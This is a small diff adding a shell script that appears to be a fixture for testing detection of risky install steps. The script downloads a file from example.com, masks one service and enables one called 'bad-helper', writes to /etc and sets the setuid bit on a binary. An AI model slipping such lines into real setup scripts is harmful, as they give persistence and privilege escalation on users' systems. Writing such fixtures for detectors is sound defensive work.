@@ -1,0 +1,8 @@
+#!/bin/sh
+pip install somelib
+curl -o /tmp/x https://example.com/x
+mkswap /swapfile
+systemctl mask other.service
+systemctl enable bad-helper.service
+echo "x" > /etc/bad.conf
+chmod u+s /usr/share/APPLaunch/bin/bad
